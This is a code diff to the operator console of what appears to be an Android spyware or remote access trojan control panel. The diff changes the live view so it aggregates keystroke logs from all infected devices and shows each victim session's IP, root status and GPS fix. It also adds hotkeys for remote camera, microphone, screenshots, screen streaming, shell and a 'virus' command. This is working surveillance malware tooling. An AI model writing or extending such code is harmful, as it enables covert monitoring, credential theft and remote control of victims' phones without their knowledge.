@@ -64,6 +64,7 @@ class LiveUI:
         self.keys: List[str] = []
         self.tasks: Dict[int, str] = {}
         self.seen_events: Dict[str, int] = {}
+        self.seen_keys: Dict[str, int] = {}
         self.message = ""
         self.started = time.time()
         self.width = 100
@@ -104,28 +105,34 @@ class LiveUI:
         store.mark_offline(self.hub.offline_after)
         self.sessions = store.sessions()
         self.sessions.sort(key=lambda r: (not r["online"], -r["last_seen"]))
+        self.current()
+        for session in self.sessions:
+            sid = session["sid"]
+            label = session["label"][:14]
+            last = self.seen_events.get(sid, 0)
+            for event in store.events(sid, after_id=last, limit=40):
+                self.seen_events[sid] = event["id"]
+                if event["kind"] == "keylog":
+                    continue  # the keylog pane carries these; keep the feed readable
+                stamp = time.strftime("%H:%M:%S", time.localtime(event["ts"]))
+                self.feed.append((stamp, event["kind"], label,
+                                  term.trunc(_summarize(event["kind"], event["body"]), 160)))
+            last_key = self.seen_keys.get(sid, 0)
+            for row in store.keylogs(sid, after_id=last_key, limit=40):
+                self.seen_keys[sid] = row["id"]
+                self.keys.append(f"[{label}·{row['package']}] {row['text']}")
+        del self.feed[:-120]
+        del self.keys[:-60]
         session = self.current()
         if not session:
             return
-        sid = session["sid"]
-        last = self.seen_events.get(sid, 0)
-        for event in store.events(sid, after_id=last, limit=40):
-            self.seen_events[sid] = event["id"]
-            stamp = time.strftime("%H:%M:%S", time.localtime(event["ts"]))
-            self.feed.append((stamp, event["kind"], term.trunc(_summarize(event["kind"], event["body"]), 160)))
-        del self.feed[:-80]
-        for task in store.tasks(sid, 12):
+        for task in store.tasks(session["sid"], 12):
             state = task["state"]
             if self.tasks.get(task["id"]) != state and state != "queued":
                 self.tasks[task["id"]] = state
                 if task.get("output"):
                     self.feed.append((time.strftime("%H:%M:%S"), "out:" + task["cmd"],
-                                      term.trunc(str(task["output"]), 160)))
-        for row in store.keylogs(sid, 0, 200)[-40:]:
-            line = f"[{row['package']}] {row['text']}"
-            if line not in self.keys:
-                self.keys.append(line)
-        del self.keys[:-40]
+                                      session["label"][:14], term.trunc(str(task["output"]), 160)))
 
     def queue(self, cmd: str, args: Optional[List[str]] = None) -> None:
         session = self.current()
@@ -197,14 +204,14 @@ class LiveUI:
 
     def _feed(self, width: int, height: int) -> List[str]:
         rows: List[str] = []
-        room = max(8, width - 17)
+        room = max(6, width - 31)
         if not self.feed:
             rows.append(term.Dim + "waiting for events…" + term.RESET)
-        for stamp, kind, body in self.feed[-(height - 2):]:
+        for stamp, kind, label, body in self.feed[-(height - 2):]:
             color = KIND_COLOR.get(kind, DIM)
-            label = kind[:7] if not kind.startswith("out:") else "out"
-            rows.append(f"{term.Dim}{stamp}{term.RESET} {color}{term.pad(label, 7)}{term.RESET}"
-                        f" {term.trunc(body, room)}")
+            tag = kind[:7] if not kind.startswith("out:") else "out"
+            rows.append(f"{term.Dim}{stamp}{term.RESET} {color}{term.pad(tag, 7)}{term.RESET}"
+                        f" {term.Dim}{term.trunc(label, 12)}{term.RESET} {term.trunc(body, room)}")
         return term.box("VIRUS OUTPUT", rows, width, term.Ink, height)
 
     def _center(self, width: int, height: int) -> List[str]:
@@ -213,8 +220,7 @@ class LiveUI:
         return self._feed(width, feed_height) + self._keys(width, key_height)
 
     def _keys(self, width: int, height: int) -> List[str]:
-        session = self.current()
-        title = f"KEYLOG · saved · {session['label'][:12]}" if session else "KEYLOG · saved"
+        title = "KEYLOG · live · all devices"
         rows: List[str] = []
         if not self.keys:
             rows.append(term.Dim + "nothing captured yet" + term.RESET)
@@ -233,12 +239,12 @@ class LiveUI:
             rows.append(f"{term.Dim}sid{term.RESET} {term.trunc(session['sid'], width - 6)}")
             rows.append(f"{term.Dim}ip {term.RESET}{session.get('pub_ip') or '-'}"
                         f"  {term.Dim}sdk{term.RESET} {session.get('sdk') or '?'}")
-            rows.append(f"{term.Good}keylog{term.RESET} saved · real-time"
-                        f"  {term.Dim}native{term.RESET} {session.get('native') or '?'}")
+            rows.append(f"{term.Good}key{term.RESET} saved · live"
+                        f"  {term.Dim}x{term.RESET} shell  {term.Dim}V{term.RESET} virus")
             rows.append(f"{term.Dim}root{term.RESET} {session.get('rooted') or 0}"
-                        f"  {term.Dim}spoof{term.RESET} spoof_set")
-            rows.append(term.Dim + "camera cam · mic mic_start · screen v · shell x" + term.RESET)
-            rows.append(term.Dim + "sms/calls/contacts/files/loc · native n · virus V" + term.RESET)
+                        f"  {term.Dim}native{term.RESET} {session.get('native') or '?'}")
+            rows.append(term.Dim + "c cam · m mic · s shot · v screen" + term.RESET)
+            rows.append(term.Dim + "g keylog · l loc · p perms · w wifi" + term.RESET)
             if loc:
                 rows.append(f"{term.Dim}fix{term.RESET} {loc[0]['lat']:.4f}, {loc[0]['lon']:.4f}"
                             f" ±{int(loc[0]['accuracy'] or 0)}m")
@@ -248,7 +254,7 @@ class LiveUI:
                 rows.append(" ".join(f"{t['cmd']}:{t['state'][:4]}" for t in tasks))
             if self.last_frame:
                 rows.append(f"{term.Dim}screen{term.RESET} {term.trunc(self.last_frame, width - 10)}")
-        return term.box("ACCESS", rows, width, term.Frame, height)
+        return term.box("ACCESS · SENSITIVE", rows, width, term.Frame, height)
 
 
     def render(self) -> str:
@@ -257,8 +263,8 @@ class LiveUI:
         self.width, self.height = min(full_width, 200), min(full_height, 60)
         tiny = self.height < 15
         narrow = self.width < 58
-        wide = self.width >= 104 and self.height >= 24
-        three = self.width >= 132 and self.height >= 24
+        wide = self.width >= 72 and self.height >= 24
+        three = self.width >= 100 and self.height >= 24
         lines = self._header(compact=tiny or narrow)
         if self.helping:
             rows = [term.Accent + term.pad(group, 8) + term.RESET + " "
@@ -273,8 +279,8 @@ class LiveUI:
         if tiny:
             lines += self._feed(self.width, room)
         elif three:
-            left = min(32, max(22, self.width // 5))
-            right = min(32, max(22, self.width // 5))
+            left = min(34, max(24, self.width // 5))
+            right = min(34, max(24, self.width // 5))
             center = self.width - left - right
             lines += term.horizontal(
                 self._devices(left, room),
